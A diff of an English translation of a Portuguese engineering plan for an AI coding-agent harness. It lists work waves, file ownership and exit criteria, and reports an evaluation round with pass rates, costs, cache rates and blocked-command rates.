-| W2-T3 cli/doctor | Q10 → Q14 → dispatch de `eval`/`stats` (→ depois de W2-T1) | `src/cli.ts`, `src/cli-commands/stats.ts` (novo), `src/orchestrator/machine.ts`, `src/skills/*`, `src/config/index.ts`, `.ai/agents/*.md`; testes `test/cli.test.ts`, `test/cli-commands/stats.test.ts`, `test/orchestrator/e2e-fake-llm.test.ts` |
-| W2-T4 subagentes | Q15 | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/hooks/registry.ts`; testes `test/tools/{subagent,team}.test.ts`, `test/hooks/registry.test.ts` |
+| W2-T1 eval | Q11 | `src/eval/*` (new), `src/cli-commands/eval.ts` (new), `evals/` (new), `evals/baselines/` (new); tests `test/eval/*` |
+| W2-T2 llm/cache | Q12 → Q13 | `src/kernel/llm.ts`, `src/kernel/tape.ts` (new), `src/kernel/budget.ts`; tests `test/kernel/{llm,tape,budget}.test.ts`, and the Q12.2 snapshot test in `test/kernel/prefix.test.ts` (new — does not touch `loop.test.ts`) |
+| W2-T3 cli/doctor | Q10 → Q14 → dispatch of `eval`/`stats` (→ after W2-T1) | `src/cli.ts`, `src/cli-commands/stats.ts` (new), `src/orchestrator/machine.ts`, `src/skills/*`, `src/config/index.ts`, `.ai/agents/*.md`; tests `test/cli.test.ts`, `test/cli-commands/stats.test.ts`, `test/orchestrator/e2e-fake-llm.test.ts` |
+| W2-T4 subagents | Q15 | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/hooks/registry.ts`; tests `test/tools/{subagent,team}.test.ts`, `test/hooks/registry.test.ts` |
 
-Nenhuma trilha da onda 2 toca `src/kernel/loop.ts`.
+No track of wave 2 touches `src/kernel/loop.ts`.
 
-**Critério de saída da onda 2:** baseline k=3 das 5 salas versionado em `evals/baselines/`
-(Q11.7) com intervalo bootstrap; `hx eval smoke --check-oracles` falha nas 5 tarefas
-no repo inicial (Q11.2); `cacheHitRate` presente no report (ou L6 fechada
-negativamente, Q12.3); `bun run check` verde.
+**Exit criterion of wave 2:** k=3 baseline of the 5 rooms versioned in `evals/baselines/`
+(Q11.7) with a bootstrap interval; `hx eval smoke --check-oracles` fails on all 5 tasks
+on the initial repo (Q11.2); `cacheHitRate` present in the report (or L6 closed
+negatively, Q12.3); `bun run check` green.
 
-### Onda 3 — robustez do loop (cada item medido contra o baseline)
+### Wave 3 — loop robustness (each item measured against the baseline)
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W3-T1 **dona do loop** | Q16 → Q19 (parse) → Q17 (loop, → depois de W3-T2) → Q18 → Q20 (loop, → depois de W3-T4) | `src/kernel/loop.ts`, `src/kernel/repetition.ts` (novo), `src/subagents/profiles.ts`; testes `test/kernel/{loop,repetition}.test.ts`, `test/subagents/profiles.test.ts` |
+| W3-T1 **owner of the loop** | Q16 → Q19 (parse) → Q17 (loop, → after W3-T2) → Q18 → Q20 (loop, → after W3-T4) | `src/kernel/loop.ts`, `src/kernel/repetition.ts` (new), `src/subagents/profiles.ts`; tests `test/kernel/{loop,repetition}.test.ts`, `test/subagents/profiles.test.ts` |
 | W3-T2 llm | Q17 (`finishReason`) | `src/kernel/llm.ts`; `test/kernel/llm.test.ts` |
 | W3-T3 hooks | Q19 (registry/loader) | `src/hooks/registry.ts`, `src/hooks/loader.ts`; `test/hooks/*` |
-| W3-T4 ops/tools | Q20 (sinal e deadline) | `src/operations/*.ts`, `src/tools/registry.ts`, `src/tools/shell.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`; `test/operations/*`, `test/tools/*` |
-| W3-T5 workflow | Q21 → Q22 → Q23 | `src/validation/gates.ts`, `src/workflows/implement.ts`, `src/workflows/runner.ts`, `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts` (novo); `test/validation/*`, `test/workflows/*`, `test/orchestrator/*` |
+| W3-T4 ops/tools | Q20 (signal and deadline) | `src/operations/*.ts`, `src/tools/registry.ts`, `src/tools/shell.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`; `test/operations/*`, `test/tools/*` |
+| W3-T5 workflow | Q21 → Q22 → Q23 | `src/validation/gates.ts`, `src/workflows/implement.ts`, `src/workflows/runner.ts`, `src/orchestrator/machine.ts`, `src/orchestrator/handoff.ts` (new); `test/validation/*`, `test/workflows/*`, `test/orchestrator/*` |
 
-**Critério de saída da onda 3:** A×B contra o baseline (k=3) sem regressão de pass@1
-fora do ruído; custo por tarefa resolvida reportado; `halted_no_progress` +
-`repetition_limit` + `time_limit` aparecem com `failureClass` correto nos testes;
-`bun run check` verde.
+**Exit criterion of wave 3:** A×B against the baseline (k=3) without a pass@1 regression
+outside the noise; cost per solved task reported; `halted_no_progress` +
+`repetition_limit` + `time_limit` appear with the correct `failureClass` in the tests;
+`bun run check` green.
 
-### Onda 4 — durável e P2 condicionados
+### Wave 4 — durable and conditioned P2
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W4-T1 **dona do loop** + fs | Q27 → Q26 (checagem; cascata só com dado) → Q29 (só com dado) → Q33 (só com dado) | `src/kernel/loop.ts`, `src/tools/fs.ts`; `test/kernel/loop.test.ts`, `test/tools/fs.test.ts` |
-| W4-T2 permissões | Q28 (shell/registry) | `src/tools/shell.ts`, `src/tools/registry.ts`; `test/tools/{shell,registry}.test.ts` |
-| W4-T3 durável | Q24 → Q25 → Q28 (flag `--unsafe-yolo`, → depois de W4-T2) | `src/orchestrator/machine.ts`, `src/workflows/runner.ts`, `src/kernel/snapshot.ts` (novo), `src/cli.ts`; `test/workflows/*`, `test/kernel/snapshot.test.ts`, `test/cli.test.ts` |
-| W4-T4 isolamento | Q30 | `src/tools/team.ts`, `src/operations/worktree.ts` (novo); `test/tools/team.test.ts` |
-| W4-T5 backend | Q31 (após decisão do operador) | `src/config/index.ts`, `src/cli-commands/init.ts`; `test/config.test.ts`, `test/cli-commands/init.test.ts` |
-| W4-T6 hooks do projeto | Q32 | `.ai/hooks/*`, `package.json`, `biome.json`; `test/hooks/security-monitor.test.ts` (novo) |
+| W4-T1 **owner of the loop** + fs | Q27 → Q26 (check; cascade only with data) → Q29 (only with data) → Q33 (only with data) | `src/kernel/loop.ts`, `src/tools/fs.ts`; `test/kernel/loop.test.ts`, `test/tools/fs.test.ts` |
+| W4-T2 permissions | Q28 (shell/registry) | `src/tools/shell.ts`, `src/tools/registry.ts`; `test/tools/{shell,registry}.test.ts` |
+| W4-T3 durable | Q24 → Q25 → Q28 (flag `--unsafe-yolo`, → after W4-T2) | `src/orchestrator/machine.ts`, `src/workflows/runner.ts`, `src/kernel/snapshot.ts` (new), `src/cli.ts`; `test/workflows/*`, `test/kernel/snapshot.test.ts`, `test/cli.test.ts` |
+| W4-T4 isolation | Q30 | `src/tools/team.ts`, `src/operations/worktree.ts` (new); `test/tools/team.test.ts` |
+| W4-T5 backend | Q31 (after the operator's decision) | `src/config/index.ts`, `src/cli-commands/init.ts`; `test/config.test.ts`, `test/cli-commands/init.test.ts` |
+| W4-T6 project hooks | Q32 | `.ai/hooks/*`, `package.json`, `biome.json`; `test/hooks/security-monitor.test.ts` (new) |
 
-**Critério de saída da onda 4:** Q24.1–Q24.3 verdes; um run real abortado na
-IMPLEMENT é retomado e concluído; itens condicionados (Q26 cascata, Q29, Q33) têm no
-PR o relatório A×B que os justifica ou são registrados como "não entra" com o
-número; `bun run check` verde.
+**Exit criterion of wave 4:** Q24.1–Q24.3 green; a real run aborted in
+IMPLEMENT is resumed and completed; conditioned items (Q26 cascade, Q29, Q33) have in the
+PR the A×B report that justifies them or are recorded as "does not go in" with the
+number; `bun run check` green.
 
-### Onda 5 — backlog P3
+### Wave 5 — P3 backlog
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
 | W5-T1 | Q34 | `src/tools/subagent.ts`, `src/tools/team.ts`, `src/subagents/profiles.ts` |
 | W5-T2 | Q35 | `src/kernel/compaction.ts` |
-| W5-T3 | Q37 → Q36 (só com gatilho §11) | `src/config/index.ts`, `src/orchestrator/machine.ts`, `src/workflows/implement.ts` |
-| W5-T4 | Q38 (sozinho: G e fronteira de segurança) | `src/operations/jail.ts`, `src/workers/runner.ts` |
+| W5-T3 | Q37 → Q36 (only with the §11 trigger) | `src/config/index.ts`, `src/orchestrator/machine.ts`, `src/workflows/implement.ts` |
+| W5-T4 | Q38 (alone: G and a security boundary) | `src/operations/jail.ts`, `src/workers/runner.ts` |
 | W5-T5 | Q39 | `src/cli-commands/stats.ts` |
 
-**Critério de saída da onda 5:** cada item com seus critérios verdes ou adiado com
-gatilho registrado; nenhum regride a suíte.
+**Exit criterion of wave 5:** each item with its criteria green or postponed with a
+recorded trigger; none regresses the suite.
 
-### Onda 6 — coexistência wiki × ai-memory × compactação × cache × ai-jail
+### Wave 6 — coexistence of wiki × ai-memory × compaction × cache × ai-jail
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W6-T1 wiki/git | Q40 (feito) | `src/workflows/wiki.ts`, `src/workflows/spec.ts`; `test/workflows/wiki-git.test.ts` |
-| W6-T2 memória | Q43 (feito, com Q43.5) | `src/memory/exporter.ts`, `src/cli.ts` (só `doctor`), `src/orchestrator/machine.ts` (só a fiação do exportador); `test/memory/exporter.test.ts`, `test/cli.test.ts` |
-| W6-T3 guarda | Q42 (feito) | `test/kernel/compaction-wiki.test.ts` |
-| W6-T4 docs | Q47 (feito) | `docs/adr/ADR-0021-*.md`, `AGENTS.md` (até 2026-10-06 em .ai/) |
-| W6-T5 cache | Q41 (após Q12) | `src/wiki/briefing.ts`, `src/orchestrator/machine.ts` (`contextBlock`) |
-| — | Q44 (feito, após Q31), Q45 (com Q24, W4-T3), Q46 (com dado) | ver cada item |
+| W6-T1 wiki/git | Q40 (done) | `src/workflows/wiki.ts`, `src/workflows/spec.ts`; `test/workflows/wiki-git.test.ts` |
+| W6-T2 memory | Q43 (done, with Q43.5) | `src/memory/exporter.ts`, `src/cli.ts` (only `doctor`), `src/orchestrator/machine.ts` (only the exporter's wiring); `test/memory/exporter.test.ts`, `test/cli.test.ts` |
+| W6-T3 guard | Q42 (done) | `test/kernel/compaction-wiki.test.ts` |
+| W6-T4 docs | Q47 (done) | `docs/adr/ADR-0021-*.md`, `AGENTS.md` (until 2026-10-06 in .ai/) |
+| W6-T5 cache | Q41 (after Q12) | `src/wiki/briefing.ts`, `src/orchestrator/machine.ts` (`contextBlock`) |
+| — | Q44 (done, after Q31), Q45 (with Q24, W4-T3), Q46 (with data) | see each item |
 
-W6-T1 a W6-T4 não tocam `src/kernel/loop.ts`, `llm.ts`, `budget.ts`, `src/tools/` nem
-`src/eval/`, então rodam em paralelo à onda 2. W6-T5 compartilha `machine.ts` com a W2-T3 e
-só começa depois dela.
+W6-T1 to W6-T4 do not touch `src/kernel/loop.ts`, `llm.ts`, `budget.ts`, `src/tools/` nor
+`src/eval/`, so they run in parallel with wave 2. W6-T5 shares `machine.ts` with W2-T3 and
+only starts after it.
 
-**Critério de saída da onda 6:** Q40.1–Q40.4, Q42.1–Q42.3, Q43.1–Q43.5, Q44 (menos Q44.2, run
-real), Q47.1–Q47.2 verdes; `bun run check` verde; Q41 e Q46 com gatilho registrado na §11.
-**Cumprido** em `7896c4d`.
+**Exit criterion of wave 6:** Q40.1–Q40.4, Q42.1–Q42.3, Q43.1–Q43.5, Q44 (except Q44.2, real
+run), Q47.1–Q47.2 green; `bun run check` green; Q41 and Q46 with a trigger recorded in §11.
+**Met** in `7896c4d`.
 
-### Onda 7 — governança de recursos da máquina
+### Wave 7 — governance of machine resources
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W7-T1 recursos | Q48 (feito) | `src/kernel/resources.ts`; `src/cli.ts` (governo dos comandos pesados e `doctor`), `src/workflows/runner.ts` (admissão e OOM), `src/orchestrator/machine.ts` (fiação), `src/config/index.ts` (`[resources]`) |
+| W7-T1 resources | Q48 (done) | `src/kernel/resources.ts`; `src/cli.ts` (governance of the heavy commands and `doctor`), `src/workflows/runner.ts` (admission and OOM), `src/orchestrator/machine.ts` (wiring), `src/config/index.ts` (`[resources]`) |
 
-Não toca `src/kernel/loop.ts` (D6), `llm.ts` nem `src/tools/`.
+Does not touch `src/kernel/loop.ts` (D6), `llm.ts` nor `src/tools/`.
 
-### Onda 8 — ciclo de vida da memória do ai-memory
+### Wave 8 — lifecycle of the ai-memory memory
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| W8-T1 memória | Q49 (feito) | `src/memory/`, `src/cli-commands/memory.ts`; `src/config/index.ts` (`[memory]`), `src/orchestrator/machine.ts` (fiação), `src/cli.ts` (`hx memory`, `flushMemory`, doctor) |
+| W8-T1 memory | Q49 (done) | `src/memory/`, `src/cli-commands/memory.ts`; `src/config/index.ts` (`[memory]`), `src/orchestrator/machine.ts` (wiring), `src/cli.ts` (`hx memory`, `flushMemory`, doctor) |
 
-Não toca `src/workflows/` (A25: o fechamento vive no `run_end`, não no `wikiCloseout`).
+Does not touch `src/workflows/` (A25: the closing lives in `run_end`, not in `wikiCloseout`).
 
-### Onda 9 — rede como permissão do perfil
+### Wave 9 — network as a profile permission
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| NET rede por perfil | Q50 (feito) | `src/tools/web.ts` (novo), `src/operations/jail.ts` (`jailArgv`), `src/subagents/profiles.ts`, `src/workers/{profiles,config,capabilities,runner}.ts`; `src/orchestrator/machine.ts` (fiação), `src/cli.ts` (doctor), `src/observability/langfuse.ts` |
+| NET network per profile | Q50 (done) | `src/tools/web.ts` (new), `src/operations/jail.ts` (`jailArgv`), `src/subagents/profiles.ts`, `src/workers/{profiles,config,capabilities,runner}.ts`; `src/orchestrator/machine.ts` (wiring), `src/cli.ts` (doctor), `src/observability/langfuse.ts` |
 
-Não toca `src/kernel/loop.ts` (D6): as ferramentas de rede são `Tool` comuns e o registro vem delas.
+Does not touch `src/kernel/loop.ts` (D6): the network tools are ordinary `Tool`s and the logging comes from them.
 
-### Onda 10 — limite de inatividade separado do tempo total
+### Wave 10 — inactivity limit separate from total time
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| IDLE inatividade | Q51 (feito) | `src/kernel/idle.ts` (novo), `src/kernel/budget.ts`, `src/config/index.ts` (`[budget]`, `[budget_agentic]`), `src/workflows/{runner,types}.ts`, `src/orchestrator/machine.ts` (fiação), `src/prompts/run-context.ts`, `src/cli.ts` (doctor) |
+| IDLE inactivity | Q51 (done) | `src/kernel/idle.ts` (new), `src/kernel/budget.ts`, `src/config/index.ts` (`[budget]`, `[budget_agentic]`), `src/workflows/{runner,types}.ts`, `src/orchestrator/machine.ts` (wiring), `src/prompts/run-context.ts`, `src/cli.ts` (doctor) |
 
-Não toca `src/kernel/loop.ts` (D6): o watchdog vê o `EventLog` e para o run pelo `AbortController` do S1.
+Does not touch `src/kernel/loop.ts` (D6): the watchdog sees the `EventLog` and stops the run through S1's `AbortController`.
 
-### Onda 11 — modo agêntico honesto
+### Wave 11 — honest agentic mode
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| AG agêntico honesto | Q52 (feito) | `src/orchestrator/agentic-outcome.ts` (novo), `src/tools/agentic.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`, `src/config/index.ts` (`[git]`), `.ai/agents/manager.md`; `src/orchestrator/machine.ts` (`runAgentic`, `finishAgentic`) |
+| AG honest agentic | Q52 (done) | `src/orchestrator/agentic-outcome.ts` (new), `src/tools/agentic.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`, `src/config/index.ts` (`[git]`), `.ai/agents/manager.md`; `src/orchestrator/machine.ts` (`runAgentic`, `finishAgentic`) |
 
-Não toca `src/kernel/loop.ts` (D6) nem `src/kernel/budget.ts`: a regra de fatia é a mesma, só o teto de origem muda.
+Does not touch `src/kernel/loop.ts` (D6) nor `src/kernel/budget.ts`: the slice rule is the same, only the source ceiling changes.
 
-### Onda 13 — medição por chamada e ruído do proxy
+### Wave 13 — per-call measurement and proxy noise
 
-| Trilha | Itens | Arquivos exclusivos |
+| Track | Items | Exclusive files |
 |---|---|---|
-| LLM19 medição e proxy | Q54 (feito) | `src/kernel/llm.ts`, `src/tools/registry.ts`, `src/config/index.ts` (`DEFAULT_FALLBACK_MODELS`), `src/cli.ts` (doctor), `test/cli.test.ts`; `src/kernel/loop.ts` (só o payload do `llm_call`), `src/tools/subagent.ts`, `src/tools/team.ts`, `src/observability/langfuse.ts`, `src/orchestrator/machine.ts` (`onEvent`) |
+| LLM19 measurement and proxy | Q54 (done) | `src/kernel/llm.ts`, `src/tools/registry.ts`, `src/config/index.ts` (`DEFAULT_FALLBACK_MODELS`), `src/cli.ts` (doctor), `test/cli.test.ts`; `src/kernel/loop.ts` (only the `llm_call` payload), `src/tools/subagent.ts`, `src/tools/team.ts`, `src/observability/langfuse.ts`, `src/orchestrator/machine.ts` (`onEvent`) |
 
-### 7.1 Matriz trilha × arquivo (fontes compartilhadas entre ondas)
+### 7.1 Track × file matrix (sources shared across waves)
 
-Só arquivos que aparecem em mais de uma trilha **em ondas diferentes**; em cada linha,
-no máximo uma trilha por onda.
+Only files that appear in more than one track **in different waves**; in each row,
+at most one track per wave.
 
-| Arquivo | Onda 1 | Onda 2 | Onda 3 | Onda 4 | Onda 5 |
+| File | Wave 1 | Wave 2 | Wave 3 | Wave 4 | Wave 5 |
 |---|---|---|---|---|---|
 | `src/kernel/loop.ts` | T1 | — | T1 | T1 | — |
 | `src/tools/registry.ts` | T1 | — | T4 | T2 | — |
@@ -1254,234 +1254,234 @@ no máximo uma trilha por onda.
 | `src/workers/runner.ts` | T5 | — | — | — | T4 |
 | `src/subagents/profiles.ts` | — | — | T1 | — | T1 |
 
-Onda 6: `src/workflows/spec.ts`/`wiki.ts` (W6-T1), `src/cli.ts` e `machine.ts` (W6-T2, só
-`doctor` e a fiação do exportador) — `cli.ts` e `machine.ts` também são da W2-T3; o merge da
-onda 6 vem antes, com conflito textual pequeno e localizado.
+Wave 6: `src/workflows/spec.ts`/`wiki.ts` (W6-T1), `src/cli.ts` and `machine.ts` (W6-T2, only
+`doctor` and the exporter's wiring) — `cli.ts` and `machine.ts` also belong to W2-T3; the
+wave 6 merge comes first, with a small, localized textual conflict.
 
-## 8. Medição
+## 8. Measurement
 
-A suíte da Q11 é o instrumento das ondas 3–5. Regras:
+Q11's suite is the instrument of waves 3–5. Rules:
 
-1. **Tarefas:** as 5 salas da demo `os-study-planner` (01 Visão geral, 02, 03, 04,
-   05 Simulados), cada uma com `task.md` no formato TAREFA.md, `repo@sha` fixo
-   (anterior ao alinhamento já mesclado) e `check.sh` que falha nesse sha.
-2. **Baseline:** `evals/baselines/baseline-<sha-do-hx>.json`, k=3, gerado ao fim da onda 2
-   com o hx da onda 2. Toda comparação posterior roda as mesmas tarefas e modelos.
-3. **Métricas por tarefa:** pass@1, pass^3, `usdEquivalent`, custo por tarefa
-   resolvida, tokens não cacheados, `cacheHitRate`, iterações por fase, `wall_s`,
-   `failureClass`, taxa de `edit_file` ERRO e `run_command` BLOQUEADO.
-4. **Exclusões:** tentativas `provider`/`config` saem do denominador e são reportadas
-   à parte; se > 1/3 das tentativas, a comparação é inválida.
-5. **Decisão:** diferença dentro do intervalo bootstrap = "dentro do ruído" (não
-   prova ganho nem perda). Regressão = pass@1 cai > 1 tarefa ou USD sobe > 25%.
+1. **Tasks:** the 5 rooms of the `os-study-planner` demo (01 Visão geral, 02, 03, 04,
+   05 Simulados), each with a `task.md` in the TAREFA.md format, a fixed `repo@sha`
+   (prior to the alignment already merged) and a `check.sh` that fails on that sha.
+2. **Baseline:** `evals/baselines/baseline-<sha-do-hx>.json`, k=3, generated at the end of wave 2
+   with wave 2's hx. Every later comparison runs the same tasks and models.
+3. **Metrics per task:** pass@1, pass^3, `usdEquivalent`, cost per solved
+   task, uncached tokens, `cacheHitRate`, iterations per phase, `wall_s`,
+   `failureClass`, rate of `edit_file` ERRO and `run_command` BLOQUEADO.
+4. **Exclusions:** `provider`/`config` attempts leave the denominator and are reported
+   separately; if > 1/3 of the attempts, the comparison is invalid.
+5. **Decision:** a difference within the bootstrap interval = "within the noise" (it
+   proves neither gain nor loss). Regression = pass@1 drops > 1 task or USD rises > 25%.
 
-| Onda | Hipótese medida | Métrica decisiva |
+| Wave | Hypothesis measured | Decisive metric |
 |---|---|---|
-| 1 (pré-baseline) | Desfechos honestos | Nº de tentativas com `outcome = completed` e oráculo falhando → deve ser 0 |
-| 3 | Q16/Q18/Q20 não pioram; Q22/Q23 reduzem custo | pass@1 sem regressão; iterações do CORRECT e do reviewer; USD/tarefa resolvida |
-| 3 | Q12 + Q18 não quebram cache | `cacheHitRate` não cai |
-| 4 | Q26 cascata, Q28 escalonamento, Q29, Q33 só entram com dado | Q11.6 (ERRO ≥ 5%, BLOQUEADO frequente), tokens/tarefa, `wall_s` |
-| 5 | Q35/Q36 | só com compactação disparando ou gatilho §11 |
+| 1 (pre-baseline) | Honest outcomes | No. of attempts with `outcome = completed` and the oracle failing → must be 0 |
+| 3 | Q16/Q18/Q20 do not make things worse; Q22/Q23 reduce cost | pass@1 without regression; iterations of CORRECT and of the reviewer; USD/solved task |
+| 3 | Q12 + Q18 do not break the cache | `cacheHitRate` does not drop |
+| 4 | Q26 cascade, Q28 escalation, Q29, Q33 only go in with data | Q11.6 (ERRO ≥ 5%, frequent BLOQUEADO), tokens/task, `wall_s` |
+| 5 | Q35/Q36 | only with compaction firing or the §11 trigger |
 
-### 8.1 Medição pós-auditoria
+### 8.1 Post-audit measurement
 
-Rodada de 2026-10-03 sobre o `main` @ `df34c2d`, backend `jail` padrão (o overlay da suíte
-não declara backend), CLIProxy real, `claude-sonnet-5`, k=3, casos 01–08. Baseline versionado
-em `evals/baselines/baseline-df34c2d.json`; o anterior (`baseline-f05ae73.json`, casos 01–05) fica
-como está para comparação. Custo em USD equivalente de API.
+Round of 2026-10-03 on `main` @ `df34c2d`, default `jail` backend (the suite's overlay
+does not declare a backend), real CLIProxy, `claude-sonnet-5`, k=3, cases 01–08. Baseline versioned
+in `evals/baselines/baseline-df34c2d.json`; the previous one (`baseline-f05ae73.json`, cases 01–05) stays
+as it is for comparison. Cost in API-equivalent USD.
 
-| Métrica | `df34c2d` (01–08) |
+| Metric | `df34c2d` (01–08) |
 |---|---|
-| Tentativas válidas | 24 de 24 (0 excluídas por provider/config) |
-| pass@1 / pass^k | 87,5% (7 de 8 tarefas) / 7 de 8 |
-| Tentativas aprovadas pelo oráculo | 21 de 24; limpas 19 de 21 (03 #1 e 05 #1 passaram com `completed_unreviewed`/agent) |
-| Custo | USD 11,47 no total; USD 0,55 por tarefa resolvida |
-| Tokens | 9,74 M (0,91 M não cacheados); `cacheHitRate` 90,2% |
-| Médias por tentativa | 22,5 iterações; 231 s |
-| Ferramentas | `edit_file` ERRO 1 de 124 (0,8%); `run_command` BLOQUEADO 42 de 173 (24,3%) |
-| Por caso | 01–07: 3 de 3 cada; **08: 0 de 3** |
+| Valid attempts | 24 of 24 (0 excluded for provider/config) |
+| pass@1 / pass^k | 87.5% (7 of 8 tasks) / 7 of 8 |
+| Attempts approved by the oracle | 21 of 24; clean 19 of 21 (03 #1 and 05 #1 passed with `completed_unreviewed`/agent) |
+| Cost | USD 11.47 in total; USD 0.55 per solved task |
+| Tokens | 9.74 M (0.91 M uncached); `cacheHitRate` 90.2% |
+| Averages per attempt | 22.5 iterations; 231 s |
+| Tools | `edit_file` ERRO 1 of 124 (0.8%); `run_command` BLOQUEADO 42 of 173 (24.3%) |
+| Per case | 01–07: 3 of 3 each; **08: 0 of 3** |
 
-**Comparação com `baseline-f05ae73`** (`hx eval --compare`, só os 5 casos em comum): tarefas
-resolvidas 5 → 5; tokens por tentativa −4,2% (IC95 [−22,9%, +17,2%], dentro do ruído);
-`wall_s` 174 → 226 s. O aumento de tempo não é atribuível: a rodada dividiu a máquina com
-seis trilhas de correção em paralelo e é a primeira com o jail. Veredito do comparador:
-dentro do ruído, sem regressão.
+**Comparison with `baseline-f05ae73`** (`hx eval --compare`, only the 5 cases in common): tasks
+solved 5 → 5; tokens per attempt −4.2% (95% CI [−22.9%, +17.2%], within the noise);
+`wall_s` 174 → 226 s. The time increase cannot be attributed: the round shared the machine with
+six correction tracks in parallel and is the first one with the jail. The comparator's verdict:
+within the noise, no regression.
 
-**Achados da rodada**
+**Findings of the round**
 
-- **M2 violado no caso 08.** As três tentativas terminaram `completed`, com portões verdes e
-  revisor aprovando, e o oráculo reprovou. É o desfecho que a onda 1 queria eliminar
-  ("completed" com o contrato não cumprido): o revisor não pegou o que os testes ocultos
-  pegam. O JSONL não dizia qual critério falhou; desde `26e5645` a tentativa grava
-  `oracleFailures` e o `hx eval` imprime as linhas `FALHA`. Próximo passo: rodar o caso 08
-  de novo para ver o critério e decidir entre endurecer o revisor ou a tarefa.
-- **`run_command` BLOQUEADO 24,3%** (42 de 173) passa do limiar de "BLOQUEADO frequente" da
-  Q11.6: é o dado que a Q26 (cascata) e a Q28 pediam. Exemplos vistos nas runs reais: o
-  revisor tentando `cd /tmp 2>/dev/null; true` e `git log` fora da allowlist.
-- **Jail sem dependências na sala.** A primeira tentativa da rodada (em `7896c4d`) mostrou o
-  agente sem `node_modules` dentro do jail: a sala recebia um symlink para fora da raiz, que
-  o jail não monta (`jail.ts` `mountPath`). Corrigido em `df34c2d` (cópia reflink em disco,
-  `HX_EVAL_DIR`); os testes da suíte voltaram ao symlink em `26e5645`.
+- **M2 violated in case 08.** All three attempts ended `completed`, with green gates and the
+  reviewer approving, and the oracle failed them. It is the outcome wave 1 wanted to eliminate
+  ("completed" with the contract not met): the reviewer did not catch what the hidden tests
+  catch. The JSONL did not say which criterion failed; since `26e5645` the attempt records
+  `oracleFailures` and `hx eval` prints the `FALHA` lines. Next step: run case 08
+  again to see the criterion and decide between hardening the reviewer or the task.
+- **`run_command` BLOQUEADO at 24.3%** (42 of 173) exceeds Q11.6's "frequent BLOQUEADO"
+  threshold: it is the data Q26 (cascade) and Q28 asked for. Examples seen in the real runs: the
+  reviewer trying `cd /tmp 2>/dev/null; true` and `git log` outside the allowlist.
+- **Jail without dependencies in the room.** The round's first attempt (at `7896c4d`) showed the
+  agent without `node_modules` inside the jail: the room received a symlink to outside the root, which
+  the jail does not mount (`jail.ts` `mountPath`). Fixed in `df34c2d` (reflink copy on disk,
+  `HX_EVAL_DIR`); the suite's tests went back to the symlink in `26e5645`.
 
-**Validação real** (clones do `os-study-planner`, backend `jail`, proxy real):
+**Real validation** (clones of `os-study-planner`, `jail` backend, real proxy):
 
-| Cenário | Resultado |
+| Scenario | Result |
 |---|---|
-| `hx run` completo, tarefa A (`calculateRisk` recusa entrada inválida) | `completed`, revisor aprovou, USD 0,12 |
-| `hx run` completo, tarefa B (`riskLabel`) | `completed`, revisor aprovou, USD 0,14 |
-| `hx run --revert <id> --dry-run` | lista os 3 arquivos do run e não toca a árvore |
-| Run morto (SIGTERM) depois do IMPLEMENT → `hx resume` | retoma no VALIDATE e conclui `completed` |
-| Run morto na **primeira** fase → `hx resume` | antes de R8: recusado ("run sem state.json"); `hx run` headless sem tratamento de sinal, sem report e sem selo. Depois de R8 (`8627d94`): SIGINT → saída 130, `halted_user`, report e selo; `hx resume` conclui `completed` (USD 0,11) |
+| Full `hx run`, task A (`calculateRisk` refuses invalid input) | `completed`, reviewer approved, USD 0.12 |
+| Full `hx run`, task B (`riskLabel`) | `completed`, reviewer approved, USD 0.14 |
+| `hx run --revert <id> --dry-run` | lists the run's 3 files and does not touch the tree |
+| Run killed (SIGTERM) after IMPLEMENT → `hx resume` | resumes at VALIDATE and concludes `completed` |
+| Run killed in the **first** phase → `hx resume` | before R8: refused ("run sem state.json"); headless `hx run` without signal handling, without report and without seal. After R8 (`8627d94`): SIGINT → exit 130, `halted_user`, report and seal; `hx resume` concludes `completed` (USD 0.11) |
 
-| # | Critério | Como se verifica | Estado |
+| # | Criterion | How to verify | State |
 |---|---|---|---|
-| M1 | Baseline 01–08 com k=3 gravado em `evals/baselines/` e comparado ao `baseline-f05ae73` pelas regras desta §8 | `hx eval` (resumo e comparador) | feito: `baseline-df34c2d.json`, comparação acima |
-| M2 | Nenhuma tentativa com `outcome = completed` e oráculo falhando | resumo do `hx eval` | **falhou**: 3 tentativas do caso 08 (achado acima) |
-| M3 | Um `hx run` real no backend `jail` padrão conclui com portões verdes, e um workflow `spec` real num worktree mantém `escopo-docs` verde (Q44.2) | `report.json` das runs reais | **feito**: `hx run` real (tabela acima) e workflow `spec` real num worktree (`20261007T105559-261b5e`: DRAFT → VALIDATE → CORRECT → VALIDATE → REVIEW aprovado; `escopo-docs`, `spec-completa` e `wiki-regressao` verdes; produziu a SPEC-0017) (A85) |
+| M1 | Baseline 01–08 with k=3 recorded in `evals/baselines/` and compared to `baseline-f05ae73` by the rules of this §8 | `hx eval` (summary and comparator) | done: `baseline-df34c2d.json`, comparison above |
+| M2 | No attempt with `outcome = completed` and the oracle failing | `hx eval` summary | **failed**: 3 attempts of case 08 (finding above) |
+| M3 | A real `hx run` on the default `jail` backend concludes with green gates, and a real `spec` workflow in a worktree keeps `escopo-docs` green (Q44.2) | `report.json` of the real runs | **done**: real `hx run` (table above) and real `spec` workflow in a worktree (`20261007T105559-261b5e`: DRAFT → VALIDATE → CORRECT → VALIDATE → REVIEW approved; `escopo-docs`, `spec-completa` and `wiki-regressao` green; it produced SPEC-0017) (A85) |
 
